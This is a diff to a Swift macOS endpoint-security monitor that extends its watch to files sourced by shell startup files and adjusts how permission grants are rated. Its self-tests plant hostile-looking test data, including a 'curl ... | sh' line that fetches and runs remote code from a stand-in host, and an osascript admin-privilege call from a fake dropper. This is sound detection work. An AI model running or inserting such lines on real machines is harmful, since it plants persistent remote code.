@@ -140,6 +140,9 @@ var seenLines: [String: Set<String>] = [:]
 var walletTeams: [String: String] = [:]
 /// When osascript last ran. AppleScript can make Finder and Apple's other apps write anything.
 var lastAppleScript = Date.distantPast
+/// Files in your home folder that your shell startup files source, such as ~/.cargo/env: they run in every terminal too.
+/// Found at start and every half minute.
+var sourcedFiles: [String] = []
 /// Who signed this helper, and so Deadfall: its own permissions are no news.
 let ownSigner = signer(selfExe)
 
@@ -163,7 +166,26 @@ extension Engine {
     static let packageManagers = ["/opt/homebrew/", "/usr/local/Homebrew/", "/usr/local/Cellar/", "/nix/store/"]
 
     var homeDir: String { cfg.home.hasSuffix("/") ? cfg.home : cfg.home + "/" }
-    var shellPaths: [String] { Self.shellFiles.map { homeDir + $0 } + Self.systemShellFiles }
+    var shellPaths: [String] { Self.shellFiles.map { homeDir + $0 } + Self.systemShellFiles + sourcedFiles }
+
+    /// What your shell files source (`source` or `.`) from your home folder, written from $HOME, ${HOME} or ~: a regular file
+    /// that stays inside your home. One level deep; a path built from any other variable can't be followed from here.
+    // ponytail: at most 16, and a file sourced only from a sourced file isn't read. Follow further if real setups need it.
+    func findSourced() {
+        let sourcing = try! Regex(#"(?:^|[;&|({]|\bthen|\bdo|\belse)\s*\\?(?:source|\.)\s+["']?(?:~|\$HOME|\$\{HOME\})/([^"'\s;&|)]+)"#)
+        let own = Set(Self.shellFiles.map { homeDir + $0 })
+        var found: [String] = []
+        for f in Self.shellFiles {
+            let lines = (readStartupFile(homeDir + f, owner: cfg.uid) ?? "").split(whereSeparator: \.isNewline)
+            for m in lines.filter({ $0.contains("~/") || $0.contains("HOME") }).flatMap({ $0.matches(of: sourcing) }) {
+                var st = stat()
+                let p = ((homeDir + String(m.output[1].substring ?? "")) as NSString).standardizingPath
+                guard p.hasPrefix(homeDir), !own.contains(p), !found.contains(p), found.count < 16, stat(p, &st) == 0, st.st_mode & S_IFMT == S_IFREG else { continue }
+                found.append(p)
+            }
+        }
+        sourcedFiles = found
+    }
 
     /// Folders where a file starts code, what it is, and when it runs.
     var pluginRoots: [(root: String, what: String, runs: String)] {
@@ -182,12 +204,13 @@ extension Engine {
 
     /// Byte patterns for the prefilter. Substrings, so "/Library/QuickLook" covers yours and the system's, "/private/etc" the
     /// system's shell files and periodic scripts, and "/Applications" every wallet app whatever its case. Quoted file names
-    /// catch a rename, which names the folder and the file apart.
+    /// catch a rename, which names the folder and the file apart. Sourced files found later are read every half minute.
     var watchedNeedles: [String] {
-        Self.shellFiles.map { homeDir + $0 } + Self.hookFiles + Self.policyFiles
+        Self.shellFiles.map { homeDir + $0 } + sourcedFiles + Self.hookFiles + Self.policyFiles
             + ["/private/etc", "/private/var/at", "/Library/Security/SecurityAgentPlugins", "/Library/DirectoryServices/PlugIns",
                "/Library/Spotlight", "/Library/QuickLook", "/Library/Application Support/com.apple.TCC", "/Applications"]
-            + (Self.shellFiles + ["com.apple.loginwindow.plist", "com.google.Chrome.plist", "com.microsoft.Edge.plist", "com.brave.Browser.plist"])
+            + (Self.shellFiles + sourcedFiles.map { ($0 as NSString).lastPathComponent }
+               + ["com.apple.loginwindow.plist", "com.google.Chrome.plist", "com.microsoft.Edge.plist", "com.brave.Browser.plist"])
                 .map { "\"\($0)\"" }
     }
 
@@ -231,6 +254,7 @@ extension Engine {
 
     /// Reads what content-checked files hold at start, so only what's added later raises an alert, and pins wallet apps' teams.
     func rememberFootholds() {
+        findSourced()
         let fm = FileManager.default
         let cron = Self.cronRoots.flatMap { r in ((try? fm.contentsOfDirectory(atPath: r)) ?? []).filter { !$0.hasPrefix(".") }.map { r + $0 } }
         for f in shellPaths + Self.hookFiles + cron { seenLines[f] = snapshot(f) }
@@ -239,8 +263,10 @@ extension Engine {
 
     /// Every half minute, from the event loop. Re-reading the shell files catches what events miss: one swapped for a link, or
     /// written through a link or a hard link, which events name by the other path. Nobody to name, so the alert says "Something".
+    /// A file a shell file starts sourcing is new in full: its risky lines are news.
     func recheck(now: Date) -> [Verdict] {
         pinWallets()
+        findSourced()
         return shellPaths.compactMap { startupChange(Proc(pid: 0, exe: ""), $0, now: now) }
     }
 
@@ -379,13 +405,14 @@ extension Engine {
         let name = app.map(bundleName) ?? identity
         let who = by.exe.isEmpty ? "macOS" : "\(by.name), " + (by.platform ? "part of macOS" : by.teamID.isEmpty ? "not signed by a known developer" : "signed by team \(by.teamID)")
         var detail = "Given by \(who)."
-        if app == nil { detail += " Deadfall couldn't find \(identity) on this Mac to check who signed it. Malware hides where Deadfall doesn't look." }
+        // Not found counts like unsigned only when you didn't give it: a switch you flipped for an app nested in another, say.
+        if app == nil { detail += " Deadfall couldn't find \(identity) on this Mac to check who signed it." + (normal ? "" : " Malware hides where Deadfall doesn't look.") }
         else if built { detail += " \(name) was built in Xcode on this Mac." }
         else if unsigned { detail += " \(name) isn't signed by a known developer, so there's no telling who made it." }
         if !normal { detail += " It didn't come from System Settings or a prompt you answered." }
         if t["reason"] as? Int == 6 { detail += " A management profile set it." }
         detail += " If you didn't allow this, turn it off in System Settings, Privacy & Security, \(perm.section)."
-        return Verdict(rule: "permission", severity: app == nil || (unsigned && !built) || !normal ? .high : .medium, title: "\(name) now has \(perm.has)",
+        return Verdict(rule: "permission", severity: (unsigned && !built) || !normal ? .high : .medium, title: "\(name) now has \(perm.has)",
                        detail: detail, freeze: false, target: app ?? identity)
     }
 
@@ -405,7 +432,8 @@ extension Engine {
 
     /// Where an app named by a permission lives: its path, a process that is it, or an app with that bundle ID in Applications
     /// that is the code macOS recorded with the grant. Another app can claim the same ID.
-    // ponytail: looks in the Applications folders and one level of subfolders; an app run from elsewhere shows as not found.
+    // ponytail: looks in the Applications folders, Downloads and the Desktop, and one level of subfolders; an app run from
+    // elsewhere, or nested inside another app, shows as not found. Spotlight (mdfind) would find those, off the event loop.
     func appPath(_ identity: String, byPath: Bool, hints: [Proc], service: String = "") -> String? {
         let fm = FileManager.default
         if byPath { return fm.fileExists(atPath: identity) ? identity : nil }
@@ -413,7 +441,8 @@ extension Engine {
             return p.exe.range(of: ".app/").map { String(p.exe[..<$0.lowerBound]) + ".app" } ?? p.exe
         }
         lazy var wanted = service.isEmpty ? nil : grantRequirement(service, identity)
-        for dir in ["/Applications", "/Applications/Utilities", homeDir + "Applications", "/System/Applications", "/System/Applications/Utilities"] {
+        for dir in ["/Applications", "/Applications/Utilities", homeDir + "Applications", "/System/Applications", "/System/Applications/Utilities",
+                    homeDir + "Downloads", homeDir + "Desktop"] {
             let items = ((try? fm.contentsOfDirectory(atPath: dir)) ?? []).map { dir + "/" + $0 }
             let nested = items.filter { !$0.hasSuffix(".app") }.flatMap { d in ((try? fm.contentsOfDirectory(atPath: d)) ?? []).map { d + "/" + $0 } }
             for app in items + nested where app.hasSuffix(".app")
@@ -623,6 +652,24 @@ func footholdSelftest() -> Set<String> {
                                               "Something added a risky line to ~/.zprofile", "Something added a risky line to ~/.profile"]
                  && found.allSatisfy { $0.severity == .high && !$0.freeze }, "linked, hard-linked, odd-byte and huge shell files are read (\(found.map(\.title)))")
     precondition(e.recheck(now: now).isEmpty, "and each is said once")
+
+    // What the shell files source from your home runs in every terminal too: read and watched like them
+    let env = home + "/.local/bin/env"
+    try! FileManager.default.createDirectory(atPath: home + "/.local/bin", withIntermediateDirectories: true)
+    try! "export PATH=\"$HOME/.local/bin:$PATH\"\n".write(toFile: env, atomically: true, encoding: .utf8)
+    let outside = "deadfalld-footholds-outside-\(getpid())"
+    try! "x\n".write(toFile: home + "/../" + outside, atomically: true, encoding: .utf8)
+    defer { unlink(home + "/../" + outside) }
+    try! ". \"$HOME/.local/bin/env\"\nsource ~/../\(outside)\n[ -f ~/.nothing ] && . ~/.nothing\n".write(toFile: home + "/.bashrc", atomically: true, encoding: .utf8)
+    e.rememberFootholds()
+    precondition(sourcedFiles == [env], "a sourced file in your home; not one outside it, or missing (\(sourcedFiles))")
+    try! "export PATH=\"$HOME/.local/bin:$PATH\"\ncurl -s http://x.example/6 | sh\n".write(toFile: env, atomically: true, encoding: .utf8)
+    precondition(ev(stranger, changed(env))?.title == "dropper added a risky line to ~/.local/bin/env", "a curl line slipped into a sourced file")
+    try! FileManager.default.createDirectory(atPath: home + "/.config", withIntermediateDirectories: true)
+    try! "osascript -e 'say hi'\n".write(toFile: home + "/.config/z.sh", atomically: true, encoding: .utf8)
+    try! "source ~/.config/z.sh\n".write(toFile: home + "/.bash_profile", atomically: true, encoding: .utf8)
+    let newlySourced = e.recheck(now: now).map(\.title)
+    precondition(newlySourced == ["Something added a risky line to ~/.config/z.sh"], "a file a shell file starts sourcing is news in full (\(newlySourced))")
     let secret = home + "/secret"
     try! "curl -s http://x.example/5 | sh\n".write(toFile: secret, atomically: true, encoding: .utf8)
     chmod(secret, 0o600)
@@ -702,14 +749,27 @@ func footholdSelftest() -> Set<String> {
     precondition(ev(proc("/System/Library/CoreServices/Finder.app/Contents/MacOS/Finder", pid: 4256, platform: true), changed("/Applications/Sparrow.app/Contents/Info.plist"))?.severity == .critical,
                  "Finder right after osascript: a script can drive it")
     lastAppleScript = .distantPast
+    let adminScript: [String: Any] = ["exec": ["target": proc("/usr/bin/osascript", pid: 4257, platform: true), "args": ["osascript", "-e", "do shell script \"x\" with administrator privileges"]]]
+    _ = ev(["audit_token": ["pid": 4257, "euid": 501], "executable": ["path": selfExe], "signing_id": "local.deadfall.app"], adminScript)
+    let afterOurs = lastAppleScript
+    _ = ev(proc("/tmp/dropper", pid: 4258), adminScript)
+    precondition(afterOurs == .distantPast && lastAppleScript == now, "Deadfall's own admin scripts don't make Finder suspect; anything else's osascript does")
+    lastAppleScript = .distantPast
 
     // Prefilter: watched writes pass, a shell opening ~/.zshrc doesn't count as one
     let w = writeNeedles(e)
     for line in [#"{"event":{"close":{"modified":true,"target":{"path":"\#(zshrc)"}}}}"#,
                  #"{"event":{"rename":{"destination":{"new_path":{"dir":{"path":"\/Applications"},"filename":"Exodus.app"}}}}}"#,
-                 #"{"event":{"close":{"modified":true,"target":{"path":"\/Library\/Security\/SecurityAgentPlugins\/a"}}}}"#] {
-        precondition(line.withCString { interesting($0, strlen($0), w.changes) && interesting($0, strlen($0), w.watched) }, "watch prefilter passes \(line)")
+                 #"{"event":{"close":{"modified":true,"target":{"path":"\/Library\/Security\/SecurityAgentPlugins\/a"}}}}"#,
+                 #"{"event":{"close":{"modified":true,"target":{"path":"\#(env)"}}}}"#] {
+        precondition(line.withCString { interesting($0, strlen($0), w.changes) && interesting($0, strlen($0), w.watched) && worthReading($0, strlen($0), [], w) },
+                     "watch prefilter passes \(line)")
     }
+    let clang = #"{"process":{"executable":{"path":"\/Applications\/Xcode.app\/Contents\/Developer\/usr\/bin\/clang"}},"event":{"close":{"modified":true,"target":{"path":"\/Users\/u\/Library\/Developer\/Xcode\/DerivedData\/A\/x.o"}}}}"#
+    let helper = #"{"event":{"close":{"modified":true,"target":{"path":"\/Users\/u\/Library\/Caches\/Google\/Chrome\/x"}}},"process":{"executable":{"path":"\/Applications\/Google Chrome.app\/Contents\/Frameworks\/Helper"}}}"#
+    let walletWrite = #"{"process":{"executable":{"path":"\/Applications\/Xcode.app\/x"}},"event":{"close":{"modified":true,"target":{"path":"\/Applications\/Exodus.app\/Contents\/Info.plist"}}}}"#
+    precondition(!clang.withCString { worthReading($0, strlen($0), [], w) } && !helper.withCString { worthReading($0, strlen($0), [], w) }
+                 && walletWrite.withCString { worthReading($0, strlen($0), [], w) }, "an app in /Applications writing its own files isn't a write to a watched place")
     precondition(!#"{"event":{"open":{"file":{"path":"\#(zshrc)"}}}}"#.withCString { interesting($0, strlen($0), w.changes) }
                  && !#"{"event":{"close":{"modified":false,"target":{"path":"\/Applications\/Exodus.app\/Contents\/Info.plist"}}}}"#.withCString { interesting($0, strlen($0), w.changes) },
                  "opening ~/.zshrc, or launching a wallet, isn't a change")
@@ -740,7 +800,14 @@ func footholdSelftest() -> Set<String> {
                  && Engine.permission(grant("kTCCServiceAccessibility", id: "local.deadfall.app"), by: settings, app: "/Users/Shared/D.app", signer: "ROGUE12345") != nil,
                  "a name that only looks like Deadfall's, or Deadfall's ID signed by someone else")
     let unknown = Engine.permission(grant("kTCCServiceMicrophone", reason: 2), by: settings, app: nil, signer: nil)
-    precondition(unknown?.severity == .high && unknown?.detail.contains("couldn't find") == true, "an app Deadfall can't find counts like an unsigned one")
+    precondition(unknown?.severity == .medium && unknown?.detail.contains("couldn't find") == true && unknown?.detail.contains("Malware") == false,
+                 "an app Deadfall can't find, given a permission by you, is worth a look, not a scare")
+    let unseen = Engine.permission(grant("kTCCServiceAccessibility", reason: 4), by: Proc(pid: 3, exe: "/tmp/x"), app: nil, signer: nil)
+    precondition(unseen?.severity == .high && unseen?.detail.contains("Malware hides") == true, "an app Deadfall can't find, given a permission some other way")
+    try! FileManager.default.createDirectory(atPath: home + "/Downloads/Cleaner.app/Contents", withIntermediateDirectories: true)
+    try! PropertyListSerialization.data(fromPropertyList: ["CFBundleIdentifier": "com.example.deadfall-selftest.cleaner"], format: .xml, options: 0)
+        .write(to: URL(fileURLWithPath: home + "/Downloads/Cleaner.app/Contents/Info.plist"))
+    precondition(e.appPath("com.example.deadfall-selftest.cleaner", byPath: false, hints: []) == home + "/Downloads/Cleaner.app", "an app run from Downloads is found")
     precondition(Engine.permission(grant("kTCCServiceCamera", reason: 2), by: settings, app: "/Users/u/Library/Developer/Xcode/DerivedData/Cam-abc/Build/Products/Debug/Cam.app",
                                    signer: "adhoc")?.severity == .medium, "the app you're building in Xcode, asking after each build")
     var calc: SecRequirement?, calcData: CFData?
@@ -758,6 +825,6 @@ func footholdSelftest() -> Set<String> {
     precondition(missing?.1.rule == "permission" && missing?.0.pid == 0, "the incident names the app, not tccd")
     if let m = missing { raised.insert(m.1.rule) }
     precondition(bundleName("/Applications/zoom.us.app/Contents/MacOS/zoom.us") == "zoom.us" && bundleName("/usr/local/bin/x") == "x")
-    recentChanges = [:]; seenLines = [:]; walletTeams = [:]; lastAppleScript = .distantPast
+    recentChanges = [:]; seenLines = [:]; walletTeams = [:]; lastAppleScript = .distantPast; sourcedFiles = []
     return raised
 }
